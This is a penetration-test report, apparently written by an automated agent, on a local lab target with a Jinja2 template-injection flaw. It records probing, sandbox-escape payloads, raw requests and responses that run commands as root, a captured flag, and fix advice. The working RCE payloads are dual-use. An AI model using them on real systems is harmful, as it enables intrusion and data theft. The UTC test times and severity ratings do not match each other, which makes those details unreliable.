@@ -1,0 +1,166 @@
+# Jinja2 SSTI 渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32828/ |
+| 漏洞类型 | Jinja2 Server-Side Template Injection (SSTI) |
+| 严重度 | Critical (RCE) |
+| 执行权限 | uid=0(root) gid=0(root) groups=0(root) |
+| 测试时间 | 2026-12-04 17:44 - 17:54 UTC |
+| 交付物 | flag{e7f1e7e4-3abe-4643-9d9e-e64a767bca8b} |
+
+## 2. 任务规划
+
+### 2.1 目标定义
+
+对目标 `http://127.0.0.1:32828/` 执行 Jinja2 SSTI 渗透测试，定位注入点、确认模板引擎类型、构造 RCE 逃逸链绕过沙箱，最终读取 `flag.txt` 完整内容。
+
+### 2.2 执行策略
+
+采用递归逼近方法论，分三阶段推进：
+
+1. **注入点发现**：向 GET 参数、POST body、URL 路径、HTTP 头四类输入位置提交模板探针 `{{7*7}}`，通过响应中是否出现计算结果 `49` 确认注入点。
+2. **沙箱逃逸**：在确认的注入点上依次尝试 config 属性链、attr() 绕过链、lipsum 全局命名空间链等多种已知 Jinja2 逃逸向量。
+3. **Flag 读取**：RCE 可达后执行 `cat flag.txt` 读取目标文件。
+
+## 3. 执行过程与结果
+
+### 3.1 子任务 1-1-1: GET 参数 SSTI 探测
+
+**状态**: 已完成
+
+**执行过程**:
+
+首先向目标发送基线请求 `GET /?name={{7*7}}`，服务端返回 HTTP 200 目录列表页，响应体中未出现模板渲染结果。页面源码明确提示：
+
+> "You can call this URL with a username querystring parameter, anything you put there will be shown on the page."
+
+据此将 payload 注入到 `username` 参数：`GET /?username={{7*7}}`。
+
+**关键结果**:
+
+- 响应体: `Welcome 49!` -- 模板表达式被服务端 Jinja2 引擎渲染执行
+- 对照组 `GET /?name={{7*7}}` 返回静态目录列表，证明 `name` 非注入参数
+- 服务端指纹: `uvicorn`（Python/FastAPI）
+- 信息泄露: 无参数时页面暴露目录结构 `main.py, prestart.sh, flag.txt, Dockerfile, templates/index.html`
+
+**结论**: 唯一有效注入点为 GET 查询参数 `username`，模板引擎为 Jinja2。
+
+### 3.2 子任务 1-1-2: POST 表单 SSTI 探测
+
+**状态**: 已完成
+
+**执行过程**: 向目标发送 `POST /` 请求，body 为 `name={{7*7}}`。
+
+**关键结果**:
+
+- 响应: HTTP 405 Method Not Allowed
+- 响应头: `allow: GET`
+- 响应体: `{"detail":"Method Not Allowed"}`
+
+**结论**: 端点仅接受 GET 方法，POST 表单位置不存在 SSTI 注入点。
+
+### 3.3 子任务 1-1-3: HTTP 头 SSTI 探测
+
+**状态**: 已完成
+
+**执行过程**: 单次 GET 请求同时注入 User-Agent、Referer、Cookie、X-Forwarded-For 四个头字段为 `{{7*7}}`。
+
+**关键结果**:
+
+- 响应: HTTP 200，返回静态目录列表页（与无参数基线完全一致）
+- 响应体中未出现模板渲染结果 `49`（keyword match 仅命中 date 头中的 "2026"，为误匹配）
+
+**结论**: HTTP 头字段不经过模板渲染，不是本目标的 SSTI 注入点。
+
+### 3.4 子任务 1-2-1: Jinja2 沙箱逃逸与 RCE 链构建
+
+**状态**: 已完成
+
+**执行过程**: 在已确认的注入点 `GET /?username=` 上依次提交多种属性链 payload。
+
+| 序号 | Payload | HTTP 状态 | 结果 |
+|------|---------|-----------|------|
+| 1 | `{{config.__class__.__init__.__globals__['os'].popen('id').read()}}` | 500 | 失败 -- config 入口被沙箱阻断 |
+| 2 | `{{config\|attr('__class__')\|attr('__init__')\|attr('__globals__')\|attr('__getitem__')('os')\|attr('popen')('id')\|attr('read')()}}` | 500 | 失败 -- attr() 绕过同样被阻断 |
+| 3 | `{{lipsum.__globals__['os'].popen('id').read()}}` | 200 | **成功** |
+
+**成功 payload 完整响应**:
+
+```
+HTTP/1.1 200 OK
+date: Fri, 04 Dec 2026 09:51:48 GMT
+server: uvicorn
+content-type: text/html; charset=utf-8
+Content-Length: 48
+
+Welcome uid=0(root) gid=0(root) groups=0(root)
+!
+```
+
+**结论**: Jinja2 沙箱仅拦截了 `config` 相关属性链，`lipsum.__globals__` 路径完全畅通。服务端以 root 权限运行，任意命令执行可达。
+
+### 3.5 子任务 1-3-1: Flag 文件读取
+
+**状态**: 已完成
+
+**执行过程**: 使用已验证的 lipsum 链执行 `cat flag.txt`。
+
+**Payload**: `{{lipsum.__globals__['os'].popen('cat flag.txt').read()}}`
+
+**完整请求包**:
+
+```
+GET /?username=%7B%7Blipsum.__globals__%5B%27os%27%5D.popen%28%27cat+flag.txt%27%29.read%28%29%7D%7D HTTP/1.1
+Host: 127.0.0.1:32828
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+```
+
+**完整响应包**:
+
+```
+HTTP/1.1 200 OK
+date: Fri, 04 Dec 2026 09:52:52 GMT
+server: uvicorn
+content-type: text/html; charset=utf-8
+Content-Length: 51
+
+Welcome flag{e7f1e7e4-3abe-4643-9d9e-e64a767bca8b}!
+```
+
+**Flag 内容**: `flag{e7f1e7e4-3abe-4643-9d9e-e64a767bca8b}`
+
+flag.txt 位于容器工作目录（/app），首次执行即成功读取，无需进一步文件系统侦察。
+
+## 4. 漏洞分析
+
+### 4.1 根因
+
+Web 应用将 GET 参数 `username` 的用户输入直接嵌入 Jinja2 模板渲染管线（模板模式为 `Welcome {{ username }}!`），未对用户输入进行任何过滤或转义，导致攻击者可通过模板表达式访问 Jinja2 运行时环境中的 Python 对象。
+
+### 4.2 沙箱绕过机制
+
+Jinja2 默认沙箱对 `config` 对象的 `__class__` 属性链实施了访问限制，但 `lipsum` 函数（Jinja2 内置的模板文档生成工具）的 `__globals__` 字典未被同等保护，攻击者可通过该入口获取 `os` 模块并调用 `popen()` 执行任意系统命令。
+
+### 4.3 影响范围
+
+- 任意系统命令执行（以 root 权限）
+- 目标文件系统完整读写能力
+- 潜在的网络横向移动能力
+
+## 5. 修复建议
+
+1. 禁止将用户输入直接嵌入模板渲染管线，改用模板变量赋值语法（如 `render_template('index.html', username=input)`）。
+2. 使用 Jinja2 的 `SandboxedEnvironment` 并配置严格的属性访问策略，阻断 `__globals__`、`__class__`、`__subclasses__` 等危险属性。
+3. 对不可信输入实施白名单校验，仅允许字母数字等安全字符。
+4. 以非 root 用户运行应用进程，最小化权限边界。
+
+## 6. 结论
+
+本次渗透测试成功确认目标 `http://127.0.0.1:32828/` 存在 Jinja2 SSTI 漏洞（CWE-1336），通过 GET 参数 `username` 注入模板表达式，利用 `lipsum.__globals__` 属性链绕过 Jinja2 沙箱限制，以 root 权限执行任意系统命令，最终成功读取 `flag.txt` 文件内容。
+
+**Flag**: `flag{e7f1e7e4-3abe-4643-9d9e-e64a767bca8b}`
+
+漏洞已通过 `cybersecurity-risk` 工具落库记录，severity 为 high。
